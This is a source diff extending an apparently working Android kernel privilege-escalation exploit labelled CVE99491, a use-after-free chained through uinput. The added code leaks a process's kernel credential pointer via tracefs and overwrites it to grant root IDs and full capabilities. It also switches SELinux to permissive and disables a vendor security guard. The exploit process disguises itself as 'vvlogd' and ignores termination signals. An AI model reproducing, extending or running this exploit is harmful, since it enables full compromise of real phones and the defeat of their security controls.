@@ -4526,6 +4526,16 @@ static void park_forever(const char *why)
         pause();
 }
 
+static void runner_precreate(const char *path)
+{
+    int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0666);
+
+    if (fd >= 0) {
+        (void)fchmod(fd, 0666);
+        close(fd);
+    }
+}
+
 static int runner_stage_zero(unsigned long long target, const char *what)
 {
     for (int attempt = 1; attempt <= 3; attempt++)
@@ -5693,7 +5703,7 @@ static void hkd_child_stage(void)
                 }
             }
         }
-        (void)unlink(HKD_BASE_PATH);
+        runner_precreate(HKD_BASE_PATH);
         (void)unlink(HKD_OPEN_PATH);
         logf(done ? "[+] hkd: handshake finished\n"
                   : "[!] hkd: handshake timeout\n");
@@ -5949,7 +5959,7 @@ static void runner_neutralize_guards(void)
             int early_ksu = 0;
             int failures = 0;
 
-            (void)unlink(HKD_BASE_PATH);
+            runner_precreate(HKD_BASE_PATH);
             (void)unlink(HKD_GO_PATH);
             /* Per-slot handshake with the child (which verifies each
              * write via the BPF kernel-read and replies ok/fail).
@@ -6019,7 +6029,7 @@ static void runner_neutralize_guards(void)
                                 (void)write(gf, "R", 1);
                                 close(gf);
                             }
-                            (void)unlink(HKD_BASE_PATH);
+                            runner_precreate(HKD_BASE_PATH);
                             for (tries = 0; tries < 120 && !clean; tries++)
                             {
                                 int rf;
@@ -6079,7 +6089,7 @@ static void runner_neutralize_guards(void)
                                 (void)dprintf(gf, "N%d", ni + 1);
                                 close(gf);
                             }
-                            (void)unlink(HKD_BASE_PATH);
+                            runner_precreate(HKD_BASE_PATH);
                             for (tries = 0; tries < 120 && !ok; tries++)
                             {
                                 int rf;
@@ -6130,7 +6140,7 @@ static void runner_neutralize_guards(void)
                         logf("[!] hkd: panic_on_oops plant failed "
                              "(non-fatal)\n");
                     /* Global probe flags were never modified in this trial. */
-                    (void)unlink(HKD_BASE_PATH);
+                    runner_precreate(HKD_BASE_PATH);
                     gf = open(HKD_GO_PATH,
                               O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0666);
                     if (gf >= 0)
@@ -6259,6 +6269,563 @@ static void runner_neutralize_guards(void)
         (void)unlink(HKD_OPEN_PATH);
     }
 
+}
+
+
+/* =====================================================================
+ * Tracefs direct-cred runner path (no task->real_cred window)
+ * ===================================================================== */
+#define RUNNER_CHILD_HELLO 0x9941cce1U
+extern char **environ;
+
+static unsigned long long trace_cred_ptr_local(const unsigned char *b, size_t n,
+                                               int pid)
+{
+    unsigned long long last = 0;
+
+    for (size_t base = 0; base + TR_PAGE <= n; base += TR_PAGE) {
+        unsigned long long commit = trace_u64(b, base + 8);
+        size_t o = base + 16, end = base + 16 + commit;
+
+        if (end > base + TR_PAGE)
+            end = base + TR_PAGE;
+        while (o + 4 <= end) {
+            unsigned hdr = trace_u32(b, o), tl = hdr & 31, td = hdr >> 5;
+            size_t total;
+            int data = 0;
+
+            if (tl == 29) {
+                if (!td)
+                    break;
+                total = 4 + trace_u32(b, o + 4);
+            } else if (tl == 30 || tl == 31) {
+                total = 8;
+            } else if (tl == 0) {
+                total = 4 + trace_u32(b, o + 4);
+                data = 1;
+            } else {
+                total = 4 + tl * 4;
+                data = 1;
+            }
+            size_t py = o + (tl == 0 ? 8 : 4);
+
+            if (data && total >= 28 && py + 41 <= end &&
+                (int)trace_u32(b, py + 4) == pid) {
+                size_t elen = total - (py - o);
+                unsigned long long site = trace_u64(b, py + 8);
+                unsigned long long ptr = trace_u64(b, py + 16);
+                unsigned long long req =
+                    trace_u64(b, py + (elen >= 61 ? 32 : 24));
+
+                if (req == CRED_REQ &&
+                    (site & 0x1fffff) == CRED_SITE_LOW21)
+                    last = ptr;
+            }
+            if (total < 4)
+                break;
+            o += total;
+        }
+    }
+    return last;
+}
+
+static int runner_read_full(int fd, void *buf, size_t n)
+{
+    unsigned char *q = buf;
+    size_t got = 0;
+
+    while (got < n) {
+        ssize_t r = read(fd, q + got, n - got);
+        if (r <= 0)
+            return -1;
+        got += (size_t)r;
+    }
+    return 0;
+}
+
+static int runner_read_line_timeout(int fd, char *buf, size_t cap,
+                                    long timeout_ms)
+{
+    size_t got = 0;
+    long dl = now_ms() + timeout_ms;
+
+    while (got + 1 < cap) {
+        long left = dl - now_ms();
+        struct pollfd pf;
+        int rc;
+        ssize_t n;
+
+        if (left <= 0)
+            break;
+        pf.fd = fd;
+        pf.events = POLLIN;
+        pf.revents = 0;
+        rc = poll(&pf, 1, (int)left);
+        if (rc < 0)
+            return -1;
+        if (rc == 0)
+            break;
+        n = read(fd, buf + got, 1);
+        if (n <= 0)
+            break;
+        got++;
+        if (buf[got - 1] == '\n')
+            break;
+    }
+    buf[got] = 0;
+    return (int)got;
+}
+
+static unsigned long long runner_self_status_cap(const char *key)
+{
+    char b[4096];
+    int f = open("/proc/self/status", O_RDONLY);
+    int n;
+    char *q;
+
+    if (f < 0)
+        return ~0ULL;
+    n = (int)read(f, b, sizeof(b) - 1);
+    close(f);
+    if (n <= 0)
+        return ~0ULL;
+    b[n] = 0;
+    q = strstr(b, key);
+    if (!q)
+        return ~0ULL;
+    q += strlen(key);
+    while (*q == ' ' || *q == '\t')
+        q++;
+    return strtoull(q, NULL, 16);
+}
+
+static int wait_child_main(void)
+{
+    uint32_t hello = RUNNER_CHILD_HELLO;
+
+    setvbuf(stdout, NULL, _IONBF, 0);
+    (void)!write(4, &hello, sizeof(hello));
+    for (;;) {
+        char c;
+        ssize_t n = read(3, &c, 1);
+        uint32_t ids[4];
+
+        if (n <= 0) {
+            usleep(10000);
+            continue;
+        }
+        ids[0] = (uint32_t)getuid();
+        ids[1] = (uint32_t)geteuid();
+        ids[2] = (uint32_t)getgid();
+        ids[3] = (uint32_t)getegid();
+        if (c == 'p') {
+            (void)!write(4, ids, sizeof(ids));
+        } else if (c == 'V') {
+            char line[256];
+            unsigned long long eff = ~0ULL;
+            int len;
+
+            (void)probe_caps(&eff);
+            len = snprintf(line, sizeof(line),
+                           "v prm=%llx eff=%llx bnd=%llx\n",
+                           runner_self_status_cap("CapPrm:"), eff,
+                           runner_self_status_cap("CapBnd:"));
+            (void)!write(4, line, (size_t)len);
+        } else if (c == 'W') {
+            char *const av[] = {(char *)"/proc/self/exe",
+                                (char *)"worker", NULL};
+            execve("/proc/self/exe", av, environ);
+            _exit(3);
+        } else if (c == 'Q') {
+            _exit(0);
+        }
+    }
+}
+
+static pid_t spawn_wait_child(int cpu, int *go_out, int *st_out)
+{
+    int go[2], st[2];
+    pid_t p;
+
+    if (pipe(go) || pipe(st))
+        return -1;
+    p = fork();
+    if (p == 0) {
+        char ch;
+        int g2, s2;
+        cpu_set_t set;
+
+        close(go[1]);
+        close(st[0]);
+        CPU_ZERO(&set);
+        CPU_SET(cpu, &set);
+        sched_setaffinity(0, sizeof(set), &set);
+        g2 = fcntl(go[0], F_DUPFD, 20);
+        s2 = fcntl(st[1], F_DUPFD, 20);
+        if (g2 < 0 || s2 < 0)
+            _exit(125);
+        close(go[0]);
+        close(st[1]);
+        dup2(g2, 3);
+        close(g2);
+        dup2(s2, 4);
+        close(s2);
+        setsid();
+        if (read(3, &ch, 1) != 1)
+            _exit(126);
+        execl("/proc/self/exe", "vvlogd", "wait", (char *)NULL);
+        _exit(127);
+    }
+    if (p < 0) {
+        close(go[0]);
+        close(go[1]);
+        close(st[0]);
+        close(st[1]);
+        return -1;
+    }
+    close(go[0]);
+    close(st[1]);
+    *go_out = go[1];
+    *st_out = st[0];
+    return p;
+}
+
+static int runner_set_cap_full(struct pchain *pc, unsigned long long cred,
+                               unsigned long long off)
+{
+    int ok = 0;
+
+    for (int attempt = 1; attempt <= 3 && !ok; attempt++) {
+        if (uchain_re(pc, cred + off, EV_PWR, 0,
+                      (int)((unsigned long long)CAP_FULL >> 32)) < 0)
+            continue;
+        if (uchain_re(pc, cred + off - 4, EV_PWR, 0, -1) < 0)
+            continue;
+        ok = 1;
+    }
+    return ok ? 0 : -1;
+}
+
+static int runner_tracefs_chain(struct anchor *a, unsigned long long base,
+                                unsigned long long slide,
+                                const struct tool_opts *o)
+{
+    long spray_n = o->spray_n, spread_ms = o->spread_ms;
+    int cpu = o->cpu;
+    struct pchain pa;
+    unsigned char buf[4096];
+    unsigned char prev[64];
+    unsigned long long p0 = base + UHID_OUTQ_OFF;
+    unsigned long long R = 0, sel;
+    pid_t child;
+    int go = -1, st = -1, i, ok = 0, armed = 0;
+    uint32_t hello = 0;
+
+    memset(&pa, 0, sizeof(pa));
+    pa.a = a;
+    pa.base = base;
+    pa.slide = slide;
+    pa.pad_fd = -1;
+    g_runner_pc = &pa;
+    g_slide = slide;
+    signal(SIGHUP, SIG_IGN);
+    signal(SIGTERM, SIG_IGN);
+    signal(SIGINT, SIG_IGN);
+    if (pin_cpu(cpu) != 0) {
+        perror("sched_setaffinity");
+        return 1;
+    }
+    if (spray_setup() < 0)
+        return 1;
+    if (uinput_trigger_open() < 0)
+        PLOG("uinput pre-open failed; will retry\n");
+    g_fire_cap = 64;
+
+    /* 1. Tracefs cred leak: child exec creates its private cred at
+     * prepare_creds; capture it from the raw kmem_cache_alloc ring. */
+    trace_probe_event_enable(1);
+    child = spawn_wait_child(cpu, &go, &st);
+    if (child < 0) {
+        printf("[-] wait child fork failed\n");
+        trace_probe_event_enable(0);
+        return 1;
+    }
+    trace_wr(TR_PATH "/tracing_on", "1");
+    (void)!write(go, "A", 1);
+    usleep(60000);
+    trace_wr(TR_PATH "/tracing_on", "0");
+    {
+        unsigned char *raw = malloc(16u << 20);
+        long n = 0;
+
+        if (raw) {
+            n = trace_read_cpu(cpu, raw, 16u << 20);
+            if (n > 0)
+                R = trace_cred_ptr_local(raw, (size_t)n, (int)child);
+            free(raw);
+        }
+        if (read(st, &hello, sizeof(hello)) != (ssize_t)sizeof(hello))
+            hello = 0;
+        printf("[+] child %d cred=%#llx hello=%#x raw=%ld\n", (int)child, R,
+               hello, n);
+        PLOG("cred leak child=%d R=%#llx hello=%#x raw=%ld\n", (int)child, R,
+             hello, n);
+    }
+    trace_probe_event_enable(0);
+    if (!R || hello != RUNNER_CHILD_HELLO) {
+        printf("[-] cred leak failed\n");
+        kill(child, SIGKILL);
+        waitpid(child, NULL, 0);
+        return 1;
+    }
+
+    /* 2. UAF bootstrap with the oracle-verified short-read chain. */
+    (void)cve99491_parked_mark_in(g_run_dir);
+    if (pchain_first(&pa, p0, EV_PWR, (unsigned)((p0 >> 16) & 0xffff),
+                     (int)(p0 >> 32), spray_n, spread_ms) < 0)
+        abort_armed_and_park("bootstrap fire failed");
+    for (i = 0; i < 12 && !ok; i++) {
+        if (pc_write(&pa, base + UHID_HEAD_OFF, 0x17,
+                     (int)(p0 & 0xffffffff), spray_n) < 0)
+            break;
+        {
+            int orc = outq_read_n(a, buf, 8);
+
+            PLOG("selfcell outq_read=%d buf0=%#llx\n", orc,
+                 *(unsigned long long *)buf);
+            if (orc != 0)
+                continue;
+        }
+        ok = *(unsigned long long *)buf == p0;
+    }
+    if (!ok) {
+        printf("[!] self cell unverified (got=%#llx want=%#llx); continuing\n",
+               *(unsigned long long *)buf, p0);
+        PLOG("self cell mismatch got=%#llx want=%#llx\n",
+             *(unsigned long long *)buf, p0);
+    }
+    memcpy(prev, buf, sizeof(prev));
+    g_spread_ms = 0;
+    printf("[+] self cell %#llx\n", p0);
+    PLOG("self cell installed\n");
+
+    {
+        int tries = getenv("CVE99491_UINPUT_RETRY") &&
+                            !strcmp(getenv("CVE99491_UINPUT_RETRY"), "0")
+                        ? 1 : 5;
+
+        for (i = 0; i < tries && !armed; i++) {
+            if (g_uin_fd < 0) {
+                g_uin_fd = uinput_trigger_open();
+                if (g_uin_fd < 0) {
+                    usleep(20000);
+                    continue;
+                }
+            }
+            if (uchain_setup(&pa, slide, spray_n) == 0) {
+                armed = 1;
+                break;
+            }
+            close(g_uin_fd);
+            g_uin_fd = -1;
+            usleep(30000);
+        }
+    }
+    if (!armed)
+        abort_armed_and_park("uinput trigger unavailable in runner mode");
+    g_uchain = 1;
+    oracle_shutdown();
+
+    /* 3. Disable vr.ko's global sys_exit kill path (child is a separate
+     * task; no task_struct writes are needed here). */
+    if (runner_stage_zero(TP_SYS_EXIT_STATIC + slide + TRACEPOINT_FUNCS_OFF,
+                          "vr-sys-exit-funcs"))
+        park_forever("vr sys_exit write failed");
+
+    /* 4. SELinux permissive while keeping the policy live (initialized=1)
+     * and preserving policycap[]; only the enforcing byte is cleared. */
+    sel = SYM_SELINUX_STATE + slide + SEL_ENF_OFF;
+    {
+        unsigned w[3];
+        int k, sane = 1;
+        unsigned char *pb = (unsigned char *)w;
+
+        g_sel_orig_ok = 0;
+        memset(w, 0, sizeof(w));
+        g_read_allow_same = 1;
+        for (k = 0; k < 3; k++) {
+            memset(buf, 0, 16);
+            if (read_static(&pa, sel + 4 * k, prev, buf, 4, spray_n) != 0)
+                w[k] = 0xdeadbeefu;
+            else
+                memcpy(&w[k], buf, 4);
+        }
+        g_read_allow_same = 0;
+        g_sel_orig = w[0];
+        g_sel_orig2 = w[1];
+        g_sel_orig3 = w[2];
+        for (k = 0; k < 12; k++)
+            if (pb[k] > 1 || w[0] == 0xdeadbeefu || w[1] == 0xdeadbeefu ||
+                w[2] == 0xdeadbeefu)
+                sane = 0;
+        if (sane) {
+            g_sel_orig_ok = 1;
+            g_sel_word_mask = 7;
+        } else {
+            g_sel_orig_ok = 0;
+            g_sel_word_mask = 1;
+            g_sel_orig = 0x01010101u;
+            g_sel_orig2 = 0;
+            g_sel_orig3 = 0;
+        }
+        printf("[sel] head %#x %#x %#x mask=%u\n", w[0], w[1], w[2],
+               g_sel_word_mask);
+        PLOG("tracefs sel head %#x %#x %#x mask=%u\n", w[0], w[1], w[2],
+             g_sel_word_mask);
+        g_abort_pa = &pa;
+        g_abort_sel = sel;
+        g_abort_spray_n = spray_n;
+        memcpy(g_abort_prev, prev, sizeof(g_abort_prev));
+        g_abort_armed = 1;
+    }
+    ok = 0;
+    for (i = 0; i < 4 && !ok; i++) {
+        if (uchain_abs_defuzz(&pa, sel, 0, (int)sel_restore_word()) == 0) {
+            usleep(1000);
+            if (selinux_enforce_now() == 0)
+                ok = 1;
+        }
+    }
+    if (!ok)
+        abort_armed_and_park("selinux permissive write failed");
+    printf("[+] SELinux permissive (policy live)\n");
+    PLOG("selinux permissive\n");
+
+    /* 5. Patch the wait child's exec cred: ids, securebits, ambient and
+     * capability sets.  No real_cred swap is involved. */
+    {
+        const unsigned long long zfields[] = {
+            CR_UID, CR_UID + 8, CR_EUID, CR_EUID + 8, CR_SECUREBITS,
+            CR_CAPBSET + 8
+        };
+        uint32_t ids[4] = {~0u, ~0u, ~0u, ~0u};
+
+        for (i = 0; i < 4; i++) {
+            if (i)
+                usleep(1000);
+            (void)uchain_re(&pa, R + zfields[i % 6], EV_SYN, SYN_REPORT, 0);
+        }
+        ok = 1;
+        for (size_t z = 0; z < sizeof(zfields) / sizeof(zfields[0]); z++) {
+            int zok = 0;
+
+            for (int attempt = 0; attempt < 4 && !zok; attempt++) {
+                if (uchain_re(&pa, R + zfields[z], EV_SYN, SYN_REPORT, 0) < 0)
+                    break;
+                if (write(go, "p", 1) != 1 ||
+                    runner_read_full(st, ids, sizeof(ids)) != 0)
+                    break;
+                if (ids[0] == 0 && ids[1] == 0 && ids[2] == 0 &&
+                    ids[3] == 0)
+                    zok = 1;
+            }
+            if (!zok)
+                ok = 0;
+        }
+        if (!ok)
+            abort_armed_and_park("cred id writes did not land");
+        printf("[+] child ids zeroed\n");
+        PLOG("child ids zeroed\n");
+    }
+    {
+        struct {
+            unsigned long long off;
+            const char *key;
+        } phases[] = {
+            {CR_CAPBSET, "bnd="},
+            {CR_CAP_EFF, "eff="},
+            {CR_CAPPRM, "prm="},
+        };
+        char line[256] = "";
+
+        ok = 1;
+        for (size_t ph = 0; ph < sizeof(phases) / sizeof(phases[0]); ph++) {
+            int pok = 0;
+
+            for (int attempt = 0; attempt < 12 && !pok; attempt++) {
+                char *pk;
+                unsigned long long v;
+                char *pkey = (char *)phases[ph].key;
+
+                if (runner_set_cap_full(&pa, R, phases[ph].off) < 0)
+                    break;
+                if (write(go, "V", 1) != 1)
+                    break;
+                memset(line, 0, sizeof(line));
+                if (runner_read_line_timeout(st, line, sizeof(line), 3000) <= 0)
+                    break;
+                pk = strstr(line, pkey);
+                v = pk ? strtoull(pk + strlen(pkey), NULL, 16) : 0;
+                if (v == CAP_FULL)
+                    pok = 1;
+            }
+            printf("[%c] caps %s %s\n", pok ? '+' : '-', phases[ph].key,
+                   pok ? "verified" : "did not converge");
+            if (!pok) {
+                ok = 0;
+                break;
+            }
+        }
+        if (!ok)
+            abort_armed_and_park("capability set incomplete");
+        PLOG("child caps full\n");
+    }
+    if (getenv("CVE99491_STOP_AFTER_CRED")) {
+        uint32_t ids[4] = {~0u, ~0u, ~0u, ~0u};
+        char line[256] = {0};
+
+        if (write(go, "p", 1) == 1 &&
+            runner_read_full(st, ids, sizeof(ids)) == 0)
+            logf("[+] stop-after-cred child ids=%u/%u/%u/%u\n", ids[0],
+                 ids[1], ids[2], ids[3]);
+        if (write(go, "V", 1) == 1 &&
+            runner_read_line_timeout(st, line, sizeof(line), 3000) > 0)
+            logf("[+] stop-after-cred child caps: %s", line);
+        logf("[+] stop-after-cred parent enforce=%d\n",
+             selinux_enforce_now());
+        park_forever("stop-after-cred");
+    }
+
+    /* 6. Armed holder keeps the chain descriptors alive; re-exec the child
+     * into the privileged runner worker and run the guard handshake from
+     * this still-shell parent via the uinput chain. */
+    /* Pre-create the files that the root-side stage writes after the
+     * KernelSU module has switched SELinux back to Enforcing.  The worker
+     * is uid 0 in the shell domain; creating new files in the shell-owned
+     * /data/local/tmp needs a capability the enforcing shell policy lacks,
+     * but writing existing 0666 shell-owned files is allowed. */
+    runner_precreate("/data/local/tmp/ksu-live.stamp");
+    runner_precreate("/data/local/tmp/ksu-exposure-root.txt");
+    runner_precreate(HKD_BASE_PATH);
+    {
+        pid_t h = fork();
+
+        if (h == 0)
+            park_holder();
+        printf("[+] armed holder pid %d\n", (int)h);
+    }
+    if (write(go, "W", 1) != 1)
+        park_forever("worker wake write failed");
+    close(go);
+    runner_neutralize_guards();
+    {
+        int status = 0;
+
+        if (waitpid(child, &status, 0) == child)
+            printf("[+] child exit status=%#x\n", status);
+    }
+    park_forever("fake cred page held; reboot to clean");
+    return 0;
 }
 
 static int run_real_cred(struct anchor *a, unsigned long long base,
@@ -6744,16 +7311,21 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             abort_armed_and_park("cred swap needs the uinput chain");
         }
 
-        /* 9. Swap task->cred: the record at cred-2 stores fake[0..5] at
-         * task+2304 and puts its type word on real_cred[6..7].  The
-         * uinput path injects one EV_PWR event; the D fake is rewritten
-         * in the anchor first, so no reclaim is involved. */
+        /* 9. Swap task->cred and immediately repair real_cred[6..7].
+         * The record at cred-2 puts its type word on real_cred[6..7], so
+         * real_cred is non-canonical until the repair EV_ABS write lands.
+         * Perform the repair as the very next chain write and keep syscalls
+         * in this window to getuid()/getgid() only: no usleep/printf/PLOG
+         * while real_cred is wild (6.6 vivo panics in that window). */
         ok = 0;
         {
             int ufail = 0;
+            int rval = (int)((((unsigned long long)fake & 0xffff) << 16) |
+                             0xffff);
 
             for (i = 0; i < 5 && !ok; i++) {
                 int wrote = 0;
+                int repaired = 0;
 
                 if (g_uchain && !ufail)
                     wrote = uchain_re(&pa, task + TS_OFF_CRED - 2, EV_PWR,
@@ -6766,47 +7338,35 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                     wrote = 1;
                 if (!wrote)
                     break;
-                usleep(1000);
-                printf("[*] swap %d: uid=%u gid=%u\n", i + 1,
-                       (unsigned)getuid(), (unsigned)getgid());
-                PLOG("swap %d uid=%u gid=%u\n", i + 1, (unsigned)getuid(),
-                     (unsigned)getgid());
-                if (getuid() == 0 && getgid() == 0)
-                    ok = 1;
-                if (!ok && g_uchain && !ufail) {
-                    printf("[!] uinput chain miss; pad chain fallback\n");
-                    PLOG("uinput swap miss; pad fallback\n");
-                    ufail = 1;
+                if (getuid() != 0 || getgid() != 0)
+                    continue;
+                if (g_uchain && !ufail) {
+                    repaired = uchain_re(&pa, task + TS_OFF_REAL_CRED + 6,
+                                         EV_ABS, 0, rval) == 0;
+                    if (!repaired) {
+                        PLOG("uinput repair miss; pad fallback\n");
+                        ufail = 1;
+                        g_uchain = 0;
+                    }
                 }
+                if (!repaired) {
+                    if (pchain_re(&pa, task + TS_OFF_REAL_CRED + 6, EV_ABS,
+                                  0, rval, spray_n) < 0)
+                        abort_armed_and_park("real_cred repair failed");
+                    spray_drain();
+                }
+                ok = 1;
             }
             if (ufail)
                 g_uchain = 0;
         }
         if (!ok)
             abort_armed_and_park("cred swap did not land");
-        /* No capget here: it reads __task_cred() = real_cred, which still
-         * carries the record's type word until the repair below. */
-
-        /* 10. Restore real_cred[6..7] = 0xffff.  The EV_ABS store writes
-         * four bytes at cred-2: 0xffff for real_cred, fake[0..1] back
-         * over cred[0..1] (idempotent).  This window is the most
-         * panic-sensitive one; the uinput path keeps it to one event. */
-        {
-            int val = (int)((((unsigned long long)fake & 0xffff) << 16) |
-                            0xffff);
-            for (i = 0; i < 3; i++) {
-                if (g_uchain) {
-                    if (uchain_re(&pa, task + TS_OFF_REAL_CRED + 6, EV_ABS,
-                                  0, val) < 0)
-                        break;
-                } else {
-                    if (pchain_re(&pa, task + TS_OFF_REAL_CRED + 6, EV_ABS,
-                                  0, val, spray_n) < 0)
-                        break;
-                    spray_drain();
-                }
-            }
-        }
+        printf("[*] swap: uid=%u gid=%u\n", (unsigned)getuid(),
+               (unsigned)getgid());
+        PLOG("swap uid=%u gid=%u\n", (unsigned)getuid(), (unsigned)getgid());
+        /* No capget here: it reads __task_cred() = real_cred, which was
+         * only repaired a moment ago by the uinput write above. */
 
         /* Breadcrumb placed AFTER the repair: real_cred is valid again, so a
          * syscall here is safe.  A crashed run now tells us whether it died
@@ -7474,9 +8034,36 @@ int main(int argc, char **argv) {
     int i;
 
     g_runner_pid = getpid();
+    if (argc > 1 && !strcmp(argv[1], "wait")) {
+        g_child_entry = 1;
+        setvbuf(stdout, NULL, _IONBF, 0);
+        signal(SIGPIPE, SIG_IGN);
+        g_debug_logging = getenv("KSU_RUNNER_DEBUG") &&
+                          !strcmp(getenv("KSU_RUNNER_DEBUG"), "1");
+        return wait_child_main();
+    }
+    if (argc > 1 && !strcmp(argv[1], "worker")) {
+        g_child_entry = 1;
+        g_runner_mode = 1;
+        prctl(PR_SET_NAME, "vvlogd", 0, 0, 0);
+        signal(SIGPIPE, SIG_IGN);
+        signal(SIGHUP, SIG_IGN);
+        signal(SIGTERM, SIG_IGN);
+        signal(SIGINT, SIG_IGN);
+        setvbuf(stdout, NULL, _IONBF, 0);
+        g_debug_logging = getenv("KSU_RUNNER_DEBUG") &&
+                          !strcmp(getenv("KSU_RUNNER_DEBUG"), "1");
+        runner_privileged_child();
+        _exit(0);
+    }
     if (argc > 1 && !strcmp(argv[1], "fake")) {
         g_runner_mode = 1;
         arg_start = 2;
+        /* AF_UNIX skb data is accounted into kmalloc-cg-2k on this kernel,
+         * while wacom's input_dev lives in kmalloc-2k; the UDP loopback
+         * spray allocates from kmalloc-2k. */
+        if (!getenv("CVE99491_SPRAY_UDP"))
+            setenv("CVE99491_SPRAY_UDP", "1", 1);
         prctl(PR_SET_NAME, "vvlogd", 0, 0, 0);
         signal(SIGPIPE, SIG_IGN);
         signal(SIGHUP, SIG_IGN);
@@ -7988,5 +8575,7 @@ int main(int argc, char **argv) {
         .spread_ms = spread_ms,
         .syms_path = syms_path,
     };
+    if (g_runner_mode)
+        return runner_tracefs_chain(&a, base, slide, &o);
     return run_real_cred(&a, base, slide, &o);
 }
